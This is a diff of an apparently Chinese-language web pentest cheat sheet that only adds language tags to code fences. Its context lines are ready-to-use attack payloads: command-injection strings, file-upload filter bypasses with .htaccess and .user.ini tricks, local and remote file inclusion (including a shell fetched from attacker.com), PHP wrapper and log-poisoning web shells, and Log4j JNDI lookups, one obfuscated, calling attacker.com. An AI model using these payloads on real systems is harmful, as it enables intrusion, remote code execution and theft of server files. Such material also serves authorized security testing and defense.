@@ -28,7 +28,7 @@ php://filter/zlib.deflate/convert.base64-encode/resource=config.php
 
 ## 3. 命令注入
 
-```
+```text
 ; whoami
 | whoami
 & whoami
@@ -42,14 +42,14 @@ $(whoami)
 
 Linux:
 
-```
+```text
 sleep 5
 ping -c 5 127.0.0.1
 ```
 
 Windows:
 
-```
+```text
 timeout /t 5
 ping -n 5 127.0.0.1
 ```
@@ -94,7 +94,7 @@ java -jar ysoserial.jar Groovy1 "command"
 
 ### 基础绕过
 
-```
+```text
 filename=shell.php
 filename=shell.jpg (包含PHP代码)
 Content-Type: image/jpeg
@@ -102,7 +102,7 @@ Content-Type: image/jpeg
 
 ### 扩展名绕过
 
-```
+```text
 shell.php
 shell.php5
 shell.php4
@@ -113,21 +113,21 @@ shell.phar
 
 ### 双扩展名
 
-```
+```text
 shell.php.jpg
 shell.jpg.php
 ```
 
 ### 00截断
 
-```
+```text
 shell.php%00.jpg
 shell.php .jpg
 ```
 
 ### .htaccess
 
-```
+```text
 AddType application/x-httpd-php .jpg
 <FilesMatch "jpg">
 SetHandler application/x-httpd-php
@@ -136,7 +136,7 @@ SetHandler application/x-httpd-php
 
 ### .user.ini
 
-```
+```text
 auto_prepend_file=shell.jpg
 auto_append_file=shell.jpg
 ```
@@ -153,21 +153,21 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ### 本地文件包含
 
-```
+```text
 ?page=../../../../etc/passwd
 ?page=/var/www/html/config.php
 ```
 
 ### 远程文件包含
 
-```
+```text
 ?page=http://attacker.com/shell.txt
 ?page=php://input
 ```
 
 ### 伪协议
 
-```
+```text
 php://filter/convert.base64-encode/resource=config.php
 php://input
 data://text/plain,<?php system('id');?>
@@ -180,14 +180,14 @@ expect://id
 
 ### Apache日志
 
-```
+```text
 访问: <?php system($_GET['cmd']);?>
 ?page=/var/log/apache2/access.log&cmd=whoami
 ```
 
 ### SSH日志
 
-```
+```bash
 ssh "<?php system('id');?>"@target.com
 ?page=/var/log/auth.log&cmd=id
 ```
@@ -208,7 +208,7 @@ copy 1.jpg /b + shell.php /b shell.jpg
 
 ## 10. .htaccess利用
 
-```
+```text
 # 方法1: AddType
 AddType application/x-httpd-php .jpg
 
@@ -240,7 +240,7 @@ php_value auto_prepend_file "shell.jpg"
 
 ### Log4j (CVE-2021-44228)
 
-```
+```text
 ${jndi:ldap://attacker.com/a}
 ${${::-j}${::-n}${::-d}${::-i}:${::-l}${::-d}${::-a}${::-p}://attacker.com/a}
 ```
